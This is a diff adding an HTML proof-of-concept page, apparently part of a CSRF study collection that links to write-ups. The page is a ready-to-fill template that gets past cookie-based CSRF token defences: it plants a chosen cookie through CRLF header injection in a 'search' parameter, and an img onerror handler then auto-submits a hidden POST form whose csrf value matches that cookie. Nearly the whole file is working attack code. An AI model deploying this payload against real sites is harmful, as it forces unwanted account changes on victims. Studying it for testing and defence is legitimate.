@@ -1,0 +1,30 @@
+<!--
+  CSRF bypass for a "secondary cookie" defense (e.g. csrfKey, or a double-submit
+  csrf cookie) — when a reflected parameter on the SAME origin lets you inject
+  an arbitrary Set-Cookie header via CRLF injection (%0d%0a).
+
+  See: writeups/csrf/05-token-tied-to-non-session-cookie.md
+       writeups/csrf/06-token-duplicated-in-cookie.md
+
+  How it works:
+    1. Confirm the header-injection bug first (usually a "search" or similar
+       reflected parameter that writes unescaped into a response header).
+    2. The <img> below points at a URL that triggers the server to set the
+       cookie you want on the victim's browser. The image load itself fails
+       (it's not real image data) — that failure is what triggers onerror.
+    3. onerror then submits the real hidden form, whose csrf value you've set
+       to MATCH whatever you just planted via the cookie-injection URL.
+
+  Replace TARGET, COOKIE_NAME, COOKIE_VALUE, and the form fields below.
+-->
+<html>
+  <body>
+    <img src="https://TARGET/?search=test%0d%0aSet-Cookie:%20COOKIE_NAME=COOKIE_VALUE%3b%20SameSite=None"
+         onerror="document.forms[0].submit()">
+
+    <form action="https://TARGET/change-endpoint" method="POST">
+      <input type="hidden" name="param1" value="attacker-controlled-value" />
+      <input type="hidden" name="csrf" value="COOKIE_VALUE" /> <!-- must match the planted cookie -->
+    </form>
+  </body>
+</html>
